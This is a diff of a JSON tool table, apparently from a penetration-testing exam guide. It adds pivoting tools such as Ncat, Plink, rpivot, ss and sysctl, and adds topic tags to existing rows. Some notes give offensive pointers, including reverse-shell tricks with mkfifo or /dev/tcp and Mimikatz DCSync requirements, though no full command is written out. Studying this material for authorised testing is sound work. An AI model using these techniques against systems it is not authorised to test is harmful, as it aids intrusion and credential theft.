+         "Kali / Linux proxy; cross-platform agent",
+         "root or CAP_NET_ADMIN on the proxy for TUN/routes; user on the agent",
+         "v0.6+ console uses interface_create, route_add and tunnel_start; older releases differ. Not installed or run for this project.",
+         "Tunneling & Pivoting"
+        ],
+        [
          "**msfconsole**",
          "`msfconsole`",
          "metasploit-framework; `sudo apt install metasploit-framework`",
          "Kali / Linux",
          "user",
          "First start initialises the database and can take minutes. The exam rules restrict mass scanners and Metasploit modules — read them first.",
-         "Bleeding Edge Vulnerabilities, Exploit Research & Payload Handling"
+         "Bleeding Edge Vulnerabilities, Tunneling & Pivoting, Exploit Research & Payload Handling"
         ],
         [
          "**msfvenom**",
@@ -18012,13 +20989,31 @@
          "Bleeding Edge Vulnerabilities, Exploit Research & Payload Handling"
         ],
         [
+         "**Ncat**",
+         "`ncat`",
+         "nmap (ncat); `sudo apt install nmap`",
+         "Kali / Linux; cross-platform",
+         "user",
+         "Not the same as OpenBSD nc; --proxy and --exec are Ncat options. Not run for this project.",
+         "Tunneling & Pivoting"
+        ],
+        [
          "**netcat**",
          "`nc`",
          "netcat-openbsd; `sudo apt install netcat-openbsd`",
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "FTP, Other Services, Shells & File Transfer, Exploit Research & Payload Handling, Troubleshooting"
+         "FTP, Other Services, Shells & File Transfer, Tunneling & Pivoting, Exploit Research & Payload Handling, Troubleshooting"
+        ],
+        [
+         "**netstat**",
+         "`netstat`",
+         "net-tools (Linux); built in on Windows; `sudo apt install net-tools`",
+         "Kali / Linux and Windows",
+         "user for basic listing; root/System for owning PIDs",
+         "Legacy tool; ss and Get-NetTCPConnection are preferred where available.",
+         "Windows Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**OpenSSH client**",
@@ -18028,6 +21023,15 @@
          "user",
          "-o PreferredAuthentications=none is the fast way to list allowed methods.",
          "SSH, Tunneling & Pivoting"
+        ],
+        [
+         "**Plink**",
+         "`plink.exe`",
+         "PuTTY (plink.exe); `download plink.exe from the PuTTY project site`",
+         "Windows",
+         "user",
+         "First use asks for host-key confirmation; -batch -hostkey avoids the prompt. Not run for this project.",
+         "Tunneling & Pivoting"
         ],
         [
          "**ProxyChains**",
@@ -18045,7 +21049,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "Bleeding Edge Vulnerabilities, BloodHound, Linux Privilege Escalation, Shells & File Transfer"
+         "Active Directory, Bleeding Edge Vulnerabilities, BloodHound, Linux Privilege Escalation, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**rlwrap**",
@@ -18055,6 +21059,15 @@
          "user",
          "Gives history and line editing to shells and clients that have none; it is not a PTY fix on its own.",
          "Exploit Research & Payload Handling"
+        ],
+        [
+         "**rpivot**",
+         "`server.py`",
+         "GitHub: klsecservices/rpivot; `clone the repository and check your fork's Python version`",
+         "Kali / Linux",
+         "user",
+         "Creates SOCKS4 on 127.0.0.1; flags vary by fork and some still need Python 2. Not installed or run for this project.",
+         "Tunneling & Pivoting"
         ],
         [
          "**scp**",
@@ -18093,6 +21106,15 @@
          "Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
+         "**ss**",
+         "`ss`",
+         "iproute2; `sudo apt install iproute2`",
+         "Kali / Linux",
+         "user",
+         "Flags checked against the build host; -p needs privileges to see every process.",
+         "Linux Privilege Escalation, Tunneling & Pivoting, Troubleshooting"
+        ],
+        [
          "**ssh-keygen**",
          "`ssh-keygen`",
          "openssh-client; `sudo apt install openssh-client`",
@@ -18117,6 +21139,15 @@
          "Kali / Linux",
          "root on the attacker host, SSH access to the pivot",
          "Not installed on the audit host. Carries TCP only; UDP needs another tunnel.",
+         "Tunneling & Pivoting"
+        ],
+        [
+         "**sysctl**",
+         "`sysctl`",
+         "procps; `sudo apt install procps`",
+         "Kali / Linux",
+         "user to read; root to write",
+         "Values shown are runtime-only and are not persisted to /etc/sysctl.conf.",
          "Tunneling & Pivoting"
         ]
        ]
@@ -18228,7 +21259,7 @@
          "Windows",
          "local administrator (SYSTEM for some modules)",
          "Almost always blocked by AV/Defender; lsadump::dcsync also needs DCSync rights or a DC.",
-         "Bleeding Edge Vulnerabilities"
+         "Bleeding Edge Vulnerabilities, Passwords & Hashes"
         ],
         [
          "**msiexec**",
